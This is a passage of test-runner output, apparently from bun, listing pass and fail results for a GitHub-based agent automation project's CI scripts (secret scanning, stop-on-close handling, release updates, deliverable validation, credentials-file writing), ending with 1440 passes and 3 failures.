+(pass) save-agent-session.ts > a save that raises still writes the notice instead of dying on the stack trace [24.11ms]
+(pass) save-agent-session.ts > a notice that could not be posted turns the step red [17.53ms]
+(pass) save-agent-session.ts > a notice that never reads back turns the step red [1797.30ms]
+(pass) save-agent-session.ts > a run with no session to save says nothing on the thread [10.66ms]
+(pass) save-agent-session.ts > the notice names what was to be saved and what failed [0.22ms]
+
+src/entrypoints/machinery/scan-secrets.test.ts:
+(pass) the commits to scan > with the merge base known, the range is the one git answered [0.16ms]
+(pass) the commits to scan > a base nobody could name fails the scan instead of scanning nothing [0.17ms]
+(pass) the commits to scan > a base that cannot be fetched fails the scan [0.06ms]
+(pass) the commits to scan > a merge base git cannot find fails the scan [0.03ms]
+(pass) the commits to scan > the pull request's own base outranks the project's [0.04ms]
+(pass) the commits to scan > a count that fails is not a range that adds nothing [0.03ms]
+(pass) the scan > a range that adds no commit passes, with the count [0.07ms]
+(pass) the scan > a range that adds commits downloads gitleaks and scans it [0.10ms]
+(pass) the scan > a gitleaks release that cannot be resolved fails the scan [0.03ms]
+(pass) the scan > a download that fails fails the scan, and gitleaks is not run [0.05ms]
+(pass) the scan > a credential gitleaks finds is reported as one, and is non-zero [0.05ms]
+(pass) the scan > the event's base is the one read, ahead of the project's [0.01ms]
+
+src/entrypoints/machinery/stop-on-close.test.ts:
+(pass) stop-on-close.ts > asks the run to stop, and says so where the run is looking [126.04ms]
+(pass) stop-on-close.ts > a bot's close reaches nothing, and reads nothing to find that out [17.59ms]
+(pass) stop-on-close.ts > closes the work under an issue even when nothing was running on it [189.36ms]
+(pass) stop-on-close.ts > names the work it actually closed, after closing it [191.96ms]
+(pass) stop-on-close.ts > a close GitHub refused is named as still open, not counted as closed [189.54ms]
+(pass) stop-on-close.ts > a thread nobody could read at the moment of the write says so, and still asks [123.19ms]
+(pass) stop-on-close.ts > nothing running and nothing open under it is nothing to do [56.37ms]
+(pass) stop-on-close.ts > a tree it could not read fails loudly rather than staying quiet [24.54ms]
+(pass) stop-on-close.ts > a running sub-issue is stopped and told why [240.69ms]
+(pass) stop-on-close.ts > a merged pull request under the issue is left alone [134.84ms]
+(pass) stop-on-close.ts > closing a parent whose only children are merged pull requests > says nothing about stopping runs, and does not ask anything to stop [64.28ms]
+(pass) stop-on-close.ts > closing a parent whose only children are merged pull requests > with an open sub-issue, the receipt is about the close and not about a run [203.85ms]
+(pass) stop-on-close.ts > an idle root and a running child: the receipt is the root's, the stop is the child's [239.88ms]
+(pass) stop-on-close.ts > a close that did not happen is named on the receipt, not only in the log [189.28ms]
+(pass) stop-on-close.ts > an open pull request under the issue is closed with it [142.52ms]
+(pass) stop-on-close.ts and the person who closed it > the closer's run will report to them, so the receipt is left off [123.14ms]
+(pass) stop-on-close.ts and the person who closed it > a failure under a suppressed receipt is news, so the receipt is posted after all [242.35ms]
+(pass) stop-on-close.ts and the person who closed it > somebody else closed it, so the receipt is what tells them [123.60ms]
+(pass) stop-on-close.ts and the person who closed it > with no run left to report, the closer still gets the receipt [188.26ms]
+(pass) stop-on-close.ts and the person who closed it > an idle root whose only run reports to the closer gets no comment [217.60ms]
+
+src/entrypoints/machinery/stop-on-pr-close.test.ts:
+(pass) stop-on-pr-close.ts > a run holding the pull request > is asked to stop through the tag the running job polls for [31.40ms]
+(pass) stop-on-pr-close.ts > a run holding the pull request > is kept out of the next session's context [30.70ms]
+(pass) stop-on-pr-close.ts > a run holding the pull request > a merge says the work is already in, and offers no resume [30.83ms]
+(pass) stop-on-pr-close.ts > a run holding the pull request > a close that merged nothing does not claim the work landed [30.88ms]
+(pass) stop-on-pr-close.ts > a pull request nobody is holding > the run already reported: nothing to stop [24.79ms]
+(pass) stop-on-pr-close.ts > a pull request nobody is holding > an empty thread: nothing to stop, and nothing else read [24.06ms]
+(pass) stop-on-pr-close.ts > a stop already on the thread > newer than the claim is not repeated [24.99ms]
+(pass) stop-on-pr-close.ts > a stop already on the thread > older than the claim does not suppress anything [30.92ms]
+(pass) stop-on-pr-close.ts > a stop already on the thread > inside a quotation is not a request [31.22ms]
+(pass) stop-on-pr-close.ts > a thread that cannot be read fails rather than staying quiet [23.86ms]
+(pass) stop-on-pr-close.ts > a stop that did not land fails, because the comment IS the stop [36.76ms]
+(pass) stop-on-pr-close.ts > a failed post gets one retry, only behind a re-read > a transient-shaped failure posts once more, and only once more [42.69ms]
+(pass) stop-on-pr-close.ts > a failed post gets one retry, only behind a re-read > a stop the re-read finds means no retry at all [37.17ms]
+(pass) stop-on-pr-close.ts > the person who merged or closed it > the person the run will report to is sent the stop request without the receipt [44.91ms]
+(pass) stop-on-pr-close.ts > the person who merged or closed it > anybody else still gets the notice [43.55ms]
+(pass) stop-on-pr-close.ts > a missing --number is a usage error, not a silent success [17.22ms]
+
+src/entrypoints/machinery/summarize-run.test.ts:
+(pass) summarize-run.ts > the report is the step output, whole and under a delimiter the report cannot close [8.15ms]
+(pass) summarize-run.ts > the one-call refusal is published, so the comment can say the message was not a call [15.54ms]
+(pass) summarize-run.ts > publishes the run's own record, and nothing the thread owns [7.69ms]
+(pass) summarize-run.ts > no merge, and no merge-readiness answer, is read into an output [7.56ms]
+(pass) summarize-run.ts > changed reads the ops log, whatever ended the run [22.52ms]
+
+src/entrypoints/machinery/turn-label-exits.test.ts:
+(pass) turn labels after a run ends > done: the runner's last step leaves the person's label and no in-progress [101.36ms]
+(pass) turn labels after a run ends > done: the watch over the finished run leaves the person's label and no in-progress [118.98ms]
+(pass) turn labels after a run ends > done: the patrol pass leaves the person's label and no in-progress [150.72ms]
+(pass) turn labels after a run ends > stopped: the runner's last step leaves the person's label and no in-progress [100.44ms]
+(pass) turn labels after a run ends > stopped: the watch over the finished run leaves the person's label and no in-progress [118.58ms]
+(pass) turn labels after a run ends > stopped: the patrol pass leaves the person's label and no in-progress [150.46ms]
+(pass) turn labels after a run ends > limit: the runner's last step leaves the person's label and no in-progress [100.90ms]
+(pass) turn labels after a run ends > limit: the watch over the finished run leaves the person's label and no in-progress [120.63ms]
+(pass) turn labels after a run ends > limit: the patrol pass leaves the person's label and no in-progress [149.64ms]
+(pass) turn labels after a run ends > tool failure / agent error: claimed, never reported: the runner's last step leaves the person's label and no in-progress [108.00ms]
+(pass) turn labels after a run ends > tool failure / agent error: claimed, never reported: the watch over the finished run leaves the person's label and no in-progress [104.40ms]
+(pass) turn labels after a run ends > tool failure / agent error: claimed, never reported: the patrol pass leaves the person's label and no in-progress [171.17ms]
+(pass) turn labels after a run ends > cancelled, runner lost or timed out: claimed, never reported: the runner's last step leaves the person's label and no in-progress [107.32ms]
+(pass) turn labels after a run ends > cancelled, runner lost or timed out: claimed, never reported: the watch over the finished run leaves the person's label and no in-progress [104.50ms]
+(pass) turn labels after a run ends > cancelled, runner lost or timed out: claimed, never reported: the patrol pass leaves the person's label and no in-progress [171.82ms]
+(pass) turn labels after a run ends > claimed, Run agent skipped by a setup failure: the claim is closed by the notice: the runner's last step leaves the person's label and no in-progress [100.99ms]
+(pass) turn labels after a run ends > claimed, Run agent skipped by a setup failure: the claim is closed by the notice: the watch over the finished run leaves the person's label and no in-progress [120.96ms]
+(pass) turn labels after a run ends > claimed, Run agent skipped by a setup failure: the claim is closed by the notice: the patrol pass leaves the person's label and no in-progress [151.79ms]
+(pass) turn labels after a run ends > died after a hand-off started it: the runner's last step leaves the person's label and no in-progress [106.63ms]
+(pass) turn labels after a run ends > died after a hand-off started it: the watch over the finished run leaves the person's label and no in-progress [103.50ms]
+(pass) turn labels after a run ends > died after a hand-off started it: the patrol pass leaves the person's label and no in-progress [171.79ms]
+(pass) a claimed run whose Run agent was skipped > the closing step writes a notice with a run URL, and the thread it leaves frees the node [169.72ms]
+
+src/entrypoints/machinery/update-atomaton.test.ts:
+(pass) a run that cannot start > no token is a red run that touches nothing [43.50ms]
+(pass) a run that cannot start > a dirty working tree is refused before anything is written [51.40ms]
+(pass) a run that cannot start > a checkout with no manifest is refused, rather than reading as up to date [31.35ms]
+(pass) a run that cannot start > an unreadable target release is a red run, not an empty one [64.04ms]
+(pass) a run that is already settled > the tree is on the release asked for: nothing is done, nothing is called [48.78ms]
+(pass) a clean update > applies the plan, pushes the branch, opens the pull request, vouches for it and leaves the merge to the auto-merge job [162.85ms]
+(pass) a clean update > a fork's pull request on the same branch is neither rewritten nor merged [161.44ms]
+(pass) a clean update > a pull request the other run opened while this one pushed is edited, not duplicated [161.00ms]
+(pass) a clean update > the pull request this repository already has is edited, not opened again [160.80ms]
+(pass) a version whose pull request a person closed > nothing is applied, pushed, opened or started [86.64ms]
+(pass) a version whose pull request a person closed > the reason and the next step are said once on the thread that asked [153.28ms]
+(pass) a version whose pull request a person closed > a person quoting the marker does not stand in for the notice [86.36ms]
+(pass) a version whose pull request a person closed > a thread carrying only the old wire form is told once more [82.73ms]
+(pass) a version whose pull request a person closed > with no thread asking, it is said on the open notice [90.58ms]
+(pass) a version whose pull request a person closed > with neither a thread nor a notice, it is said on the pull request that was closed [90.47ms]
+(pass) a version whose pull request a person closed > a merged pull request is not a decline [163.15ms]
+(pass) a version whose pull request a person closed > reopening the pull request resumes the update on it [161.12ms]
+(pass) a clean update continued > the release that adds the entry workflow dispatches validation itself [179.01ms]
+(pass) a clean update continued > a notice standing open is closed, with the pull request named [170.13ms]
+(pass) a clean update continued > what the old release shipped and the new one dropped is sorted by two downloads alone [168.85ms]
+(pass) a clean update continued > a tree with nothing the release dropped has no such section [162.68ms]
+(pass) an update that replaces content this repository wrote > the overwrite applies, the pull request names the path, and nothing merges yet [136.67ms]
+(pass) an update that replaces content this repository wrote > a path this tree deleted is replaced too, and named [136.65ms]
+(pass) an update that replaces content this repository wrote > the thread that asked is told the merge waits for the restoring commits [142.95ms]
+(pass) an update that replaces content this repository wrote > the notice is told once, however often the update is re-dispatched [272.01ms]
+(pass) the overwrite commit > names both releases, as trailers git can read [162.72ms]
+(pass) a push that refuses an abandoned deletion > the file stays, the commit names it, and the branch is pushed [181.29ms]
+(pass) a push that refuses an abandoned deletion > a failure that names no abandoned path is still red [99.15ms]
+(pass) an update that is nothing but a name > a target whose contents match the tree's release changes nothing and opens nothing [67.33ms]
+(pass) the branch the push lands on > a second run for the same release stands down instead of replacing the first commit [331.30ms]
+(pass) the branch the push lands on > a branch carrying a commit this run did not make is left alone [126.41ms]
+(pass) the branch the push lands on > the thread that asked is told the reason and the next step [130.95ms]
+(pass) the branch the push lands on > with nobody asking, the open notice is told instead [134.67ms]
+(pass) the branch the push lands on > a stood-down branch whose pull request stands is not reset by deleting it [222.82ms]
+(pass) the branch the push lands on > with neither, nothing is posted and the log is the whole of it [121.78ms]
+(pass) the branch the push lands on > the same stand-down is not posted a second time onto the thread that asked [122.48ms]
+(pass) the branch the push lands on > the same stand-down is not posted a second time onto the notice either [129.40ms]
+(pass) the branch the push lands on > a stand-down whose words are not on the thread yet is still posted [129.75ms]
+(pass) the branch the push lands on > a thread that cannot be read is answered, rather than the report being dropped [127.93ms]
+(pass) the branch the push lands on > a branch the origin does not hold yet is pushed, as it always was [164.46ms]
+(pass) the branch the push lands on > an origin that cannot be read is a red run, not a push over what it holds [89.11ms]
+(pass) the push argv > a GitHub https remote is pushed with the update token, the checkout's header reset [0.12ms]
+(pass) the push argv > a `.git` suffix is not carried into the URL the token is put in [0.02ms]
+(pass) the push argv > a remote that is not GitHub https keeps the checkout's own credentials [0.03ms]
+(pass) the definitions a release brings > are left as the project has them, and shown as a diff in the pull request body [165.18ms]
+(pass) the definitions a release brings > a release that does not change them says so under the same heading [162.76ms]
+(pass) the config.yaml warnings in the pull request body > name a retired key and a value outside the closed set, and leave config.yaml alone [171.03ms]
+(pass) the config.yaml warnings in the pull request body > are absent when the config has nothing the release rejects [170.54ms]
+
+src/entrypoints/machinery/validate-deliverable.test.ts:
+(pass) validatorProblems > takes the errors and nothing else [0.12ms]
+(pass) validatorProblems > a successful validation yields nothing [0.02ms]
+(pass) validatorProblems > output with no errors at all yields nothing [0.02ms]
+(pass) validatorProblems > reads CRLF output [0.01ms]
+(pass) whose rules judge the tree > a tree's version comes from its own release manifest [0.25ms]
+(pass) whose rules judge the tree > a tree with no manifest cannot say which release it is [0.04ms]
+(pass) whose rules judge the tree > a manifest that is not JSON, or names no version, is refused [0.16ms]
+(pass) whose rules judge the tree > a tree of the deployed version is judged by this script's own rules, unfetched [0.08ms]
+(pass) whose rules judge the tree > a tree of another version is judged by that release's declaration [0.14ms]
+(pass) whose rules judge the tree > a tree that cannot say which release it is cannot be checked, and fetches nothing [0.04ms]
+(pass) whose rules judge the tree > an asset whose manifest is not the tag it was downloaded by is refused [0.12ms]
+(pass) whose rules judge the tree > an asset that carries no declaration is refused [0.02ms]
+(pass) whose rules judge the tree > a declaration that is not one, or names another release, is refused [0.43ms]
+(pass) whose rules judge the tree > an asset that is the tag's own declaration is used [0.14ms]
+(pass) a release that cannot be downloaded > ends the check rather than judging by the wrong rules [3.90ms]
+(pass) validateAgentDefinition with a skills tree > hands the skills directory to atoma validate [0.79ms]
+(pass) validateAgentDefinition with a skills tree > a skill atoma cannot load is a problem under the given label [0.66ms]
+(pass) the atoma that validates > a PATH atoma of the pinned version is used and nothing is downloaded [0.66ms]
+(pass) the atoma that validates > a PATH atoma of another version is replaced by the pinned download [0.61ms]
+(pass) the atoma that validates > a download that fails ends the check as cannot-check, never a pass [1.59ms]
+(pass) downloadAtoma retry policy > 618 and a connection that never completed are asked again, with 15/60/180s waits [0.14ms]
+(pass) downloadAtoma retry policy > a 404 stops at once [0.02ms]
+(pass) downloadAtoma retry policy > a 200 with a failed transfer is not a success [0.02ms]
+(pass) downloadAtoma retry policy > curl exit 0 and 200 succeeds and makes the file executable [0.10ms]
+(pass) definitionsToValidate > a tree with no models.yaml reports it as a problem and composes nothing [0.30ms]
+(pass) definitionsToValidate > a tree with its own models.yaml is composed from that, from another directory [1.83ms]
+(pass) the script, run as a pull request's job runs it > a tree with definitions and no models.yaml anywhere exits 1 and names models.yaml [27.24ms]
+
+src/entrypoints/machinery/verify-followed-definitions.test.ts:
+(pass) what the release's own verifier said about a tree > an empty report from an exit 0 is a tree that holds together [0.19ms]
+(pass) what the release's own verifier said about a tree > its problems are the problems, one per line [0.06ms]
+(pass) what the release's own verifier said about a tree > a check that could not be performed is a failure, and says why [0.06ms]
+(pass) what the release's own verifier said about a tree > an exit that is not the interface's is reported as what it is [0.05ms]
+(pass) what the release's own verifier said about a tree > an exit 0 that wrote nothing is not a pass [0.04ms]
+(pass) what the release's own verifier said about a tree > an exit 1 that said nothing is not a pass either [0.04ms]
+(pass) what the release's own verifier said about a tree > a release that names no entry is a failure, not a tree with nothing to judge [0.04ms]
+(pass) what the release's own verifier said about a tree > no release directory is a failure, not a run against the tree's copy [0.03ms]
+(pass) what the release's own verifier said about a tree > bytes that could not be produced are reported rather than run [0.04ms]
+(pass) the runner, over a release directory and a tree > the release's entry runs, and a consistent tree is exit 0 with an empty report [14.27ms]
+(pass) the runner, over a release directory and a tree > its problem is exit 1, and the line is the report [14.05ms]
+(pass) the runner, over a release directory and a tree > a tree that carries its own verifier cannot choose the verdict [14.13ms]
+(pass) the runner, over a release directory and a tree > a tree that broke its verifier does not turn a consistent tree red [13.68ms]
+(pass) the runner, over a release directory and a tree > a release directory that does not exist is a refusal, never a pass [7.63ms]
+(pass) the runner, over a release directory and a tree > an entry the release directory does not carry is a refusal naming it, even when the tree has one [7.58ms]
+(pass) the runner, over a release directory and a tree > an entry that leaves the release directory is refused [7.96ms]
+(pass) the runner, over a release directory and a tree > a program that crashed is exit 1 with the reason in the report [13.39ms]
+(pass) the runner, over a release directory and a tree > a program that exited 0 and wrote nothing is exit 1 [14.09ms]
+(pass) the runner, over a release directory and a tree > the tree under judgement is what the entry is pointed at [13.53ms]
+
+src/entrypoints/machinery/verify-update-overwrite.test.ts:
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) an update pull request whose machinery is the release's > is exempted, and the exemption names what was compared [26.71ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) an update pull request whose machinery is the release's > a follow-up commit that edits the machinery is refused, and one that edits a definition is not [57.03ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) an update pull request whose machinery is the release's > a workflow of the project's own beside the machinery is not a difference [24.39ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) an update pull request that carries more or less than the release's machinery is refused > machinery of an older release, even one that is genuine, is a downgrade [15.99ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) an update pull request that carries more or less than the release's machinery is refused > a tag that cannot be ordered is refused rather than passed [15.68ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) an update pull request that carries more or less than the release's machinery is refused > an extra file under the runtime root is refused, and named [24.53ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) an update pull request that carries more or less than the release's machinery is refused > an extra atomaton workflow is refused [24.66ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) an update pull request that carries more or less than the release's machinery is refused > bunfig.toml added where bun reads it from is refused [24.77ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) an update pull request that carries more or less than the release's machinery is refused > .github/bunfig.toml added where bun reads it from is refused [24.41ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) an update pull request that carries more or less than the release's machinery is refused > tsconfig.json added where bun reads it from is refused [24.66ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) an update pull request that carries more or less than the release's machinery is refused > .env added where bun reads it from is refused [25.02ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) an update pull request that carries more or less than the release's machinery is refused > package.json added where bun reads it from is refused [25.07ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) an update pull request that carries more or less than the release's machinery is refused > the base's own package.json, unchanged, is fine; a changed one is refused [42.49ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) a machinery that is not the release's > one byte off is refused, and the path is named [24.57ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) a machinery that is not the release's > a path the release ships and the overwrite did not write is refused, and named [24.42ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) what must never come back green > a release asset that cannot be read refuses with the reason [15.69ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) what must never come back green > an asset whose own manifest names another release refuses [15.85ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) what must never come back green > an asset with no machinery code in it refuses [15.56ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) what must never come back green > a machinery path its own manifest names and its archive lacks refuses, named [15.76ms]
+(pass) what must never come back green > a tree with no release manifest refuses [15.61ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) what must never come back green > a base whose own history cannot be read refuses [22.16ms]
+(pass) an ordinary pull request > is not an update, and keeps the deliverable check [15.63ms]
+(pass) an ordinary pull request > is ordinary when it was cut before the newest release, and names the release it came from [15.66ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: #1420's base commit could not be read: HTTP 403
+(pass) an ordinary pull request > is not ordinary when the release it was cut from could not be read [24.04ms]
+[verify-update-overwrite] the branch was cut from v0.42.1, and the tree names v0.43.0
+(pass) an ordinary pull request > is not ordinary when neither branch names the release the tree does [15.49ms]
+[verify-update-overwrite] the branch was cut from v0.42.1, and the tree names v0.43.0
+(pass) an ordinary pull request > leaves a genuine update an update [23.84ms]
+(pass) which paths are compared > the code that runs is machinery, and the project's own files are not [0.05ms]
+(pass) the script > writes why a release could not be read and exits refused [39.42ms]
+(pass) the script > an ordinary branch cut before the newest release is answered ordinary, from the pull request's own base [59.45ms]
+(pass) the script > a base branch that cannot be read is logged, and the default branch's comparison decides [51.71ms]
+
+src/entrypoints/machinery/wait-for-required-check.test.ts:
+(pass) wait-for-required-check > a pull request that already reports the required check passes on the first read [16.75ms]
+(pass) wait-for-required-check > it keeps waiting while the rollup carries only other checks, and passes when the required one arrives [23.60ms]
+(pass) wait-for-required-check > a check that never registers fails the step with the sentence a person can act on [23.12ms]
+(pass) wait-for-required-check > a read that cannot be made is not the check having registered [16.48ms]
+(pass) wait-for-required-check > a call without a pull request number is a usage error, not a wait [9.80ms]
+(pass) checkWaitOptions > by default it waits an hour, so a congested Actions queue does not fail a release [0.08ms]
+
+src/entrypoints/machinery/warn-runs-on.test.ts:
+(pass) warnings about the runner variables > a valid value on a private repository says nothing [0.25ms]
+(pass) warnings about the runner variables > a value that is not a JSON array is reported [0.09ms]
+(pass) warnings about the runner variables > a variable set on a public repository is reported as ignored [0.02ms]
+(pass) warnings about the runner variables > a self-hosted runs_on in config.yaml is reported on a public repository only [0.08ms]
+
+src/entrypoints/machinery/watch-for-stop.test.ts:
+(pass) watch-for-stop.ts > finds a stop request posted after the run started [0.06ms]
+(pass) watch-for-stop.ts > ignores a stop request from an earlier run [0.02ms]
+(pass) watch-for-stop.ts > ignores ordinary comments [0.01ms]
+(pass) watch-for-stop.ts > acts on a request whose timestamp cannot be read [0.02ms]
+(pass) watch-for-stop.ts > a stop tag a person wrote is not a request [0.01ms]
+(pass) watch-for-stop.ts > the machinery's receipt is a request [0.01ms]
+(pass) watch-for-stop.ts > nothing at all is not a stop
+(pass) watch-for-stop.ts > a stop tag inside a quoted notice is not a stop request [0.05ms]
+(pass) watch-for-stop.ts > a stop tag in a notice's own prose is a request, even when it quotes [0.03ms]
+(pass) stopRequestedSince > finds a stop written on the second page of the delta [28.66ms]
+(pass) stopRequestedSince > a second page with no stop on it is not a stop [27.80ms]
+(pass) stopRequestedSince > a stop on a short first page is found from one request [20.47ms]
+(pass) stopRequestedSince > the second poll sends the ETag and a 304 is not a stop [26.39ms]
+(pass) stopRequestedSince > a failed read is not a stop [20.23ms]
+
+src/entrypoints/machinery/write-credentials-file.test.ts:
+(pass) collect > takes the credentials the run always needs [0.09ms]
+(pass) collect > takes nothing it was not asked for [0.03ms]
+(pass) collect > puts a declared credential under its own name [0.03ms]
+(pass) collect > omits an empty value rather than writing it [0.02ms]
+::warning::config.yaml declares MISSING_TOKEN, but this repository has no secret by that name. Whatever needs it will fail.
+(pass) collect > warns about a declared credential the repository does not have [0.02ms]
+::warning::ATOMATON_SECRET_NAMES was not valid JSON; no declared credentials will be written.
+(pass) collect > survives a names value that is not JSON [0.05ms]
+(pass) collect > includes the Copilot token, so that provider works through this path [0.01ms]
+(pass) write-credentials-file.ts > writes a JSON object atoma can read [7.46ms]
+(pass) write-credentials-file.ts > refuses to run without a destination [7.10ms]
+
+src/entrypoints/machinery/write-issue-tree-dashboard.test.ts:
+(pass) checksOf > no commit reported yet is pending, not success [0.06ms]
+(pass) checksOf > a failed check run or commit status is failing [0.04ms]
+(pass) checksOf > success, with skipped suites still success [0.02ms]
+(pass) checksOf > a failure anywhere among the suites is failing [0.01ms]
+(pass) issuesForPr > the atomaton branch names the issue it delivers [0.09ms]
+(pass) issuesForPr > the branch wins over the body, so a sub-issue's PR is not also its parent's [0.01ms]
+(pass) issuesForPr > closing keywords in the body link the issues when the branch names none [0.06ms]
+(pass) issuesForPr > `Part of #N`, which create_pr writes, links the issue [0.01ms]
+(pass) issuesForPr > a bare #mention without a keyword links nothing [0.01ms]
+(pass) repoCoordinates > OWNER/REPO splits; anything else refuses [0.06ms]
+(pass) agentOf > the newest footer names the agent [0.07ms]
+(pass) agentOf > a claim posted after the run does not hide it [0.01ms]
+(pass) agentOf > a thread with no run in it names nobody [0.01ms]
+(pass) agentOf > only a well-formed agent name is read out of a footer
+(pass) commentersOf > most recent first, and the opener is not a commenter of their own thread [0.06ms]
+(pass) commentersOf > two is what the row has room for, and each person once [0.02ms]
+(pass) commentersOf > a comment whose author is gone is skipped, avatar and all [0.01ms]
+(pass) issueDataOf and prDataOf > an issue carries its author, its commenters and the agent that last ran [0.08ms]
+(pass) issueDataOf and prDataOf > a pull request carries its title, labels, checks and agent [0.08ms]
+(pass) issueDataOf and prDataOf > a deleted account's author is nobody, not an empty login [0.01ms]
+(pass) collectIssues > a pull request lands on the issue its branch names, with its own row's facts [0.73ms]
+(pass) collectIssues > a pull request naming an issue the walk did not fetch is not on the page [0.07ms]
+(pass) collectIssues > a person's re-parenting after work started does not move the issue on the page [0.18ms]
+(pass) collectIssues > an issue's own state comes through as the page's machine state [0.04ms]
+(pass) the page a close writes > with no --run-number the page is written and names no run [32.21ms]
+(pass) the page a close writes > the closed node reads done even while its label still says needs you [32.04ms]
+(pass) the page a close writes > --run-number is still what a run's own step puts on the page [31.41ms]
+(pass) the page a close writes > --stdout --json prints data.json, with the closed node done [31.52ms]
+
+src/entrypoints/machinery/write-metrics-report.test.ts:
+(pass) skillsUnder > names a skill by the directory its SKILL.md sits in [0.33ms]
+(pass) skillsUnder > a directory that is not there is not an empty catalogue [0.03ms]
+(pass) skillsUnder > a directory with no skill in it is not an empty catalogue either [0.08ms]
+(pass) skillsUnder > ignores a loose .md and the resources beside a SKILL.md [0.14ms]
+(pass) classifyCall > a bash call is read for what the command was doing [0.28ms]
+(pass) classifyCall > a name this server no longer has classifies nothing [0.02ms]
+(pass) classifyCall > load_skill is read for the skill, under any prefix [0.02ms]
+(pass) classifyCall > arguments that will not parse are a call with nothing in it [0.03ms]
+(pass) classifyCall > a tool that is neither carries nothing
+
+3 tests failed:
+(fail) dispatch-post-merge.ts > re-invokes the origin agent when the parent is open [88.29ms]
+(fail) dispatch-post-merge.ts > re-invokes the agent a tag on the thread names, when the body names none [89.40ms]
+(fail) report-config-findings starting the agent > dispatches the agent the config named, on the issue it opened [71.64ms]
+
+ 1440 pass
+ 3 fail
+ 4287 expect() calls
+Ran 1443 tests across 86 files. [174.30s]
+exit 1
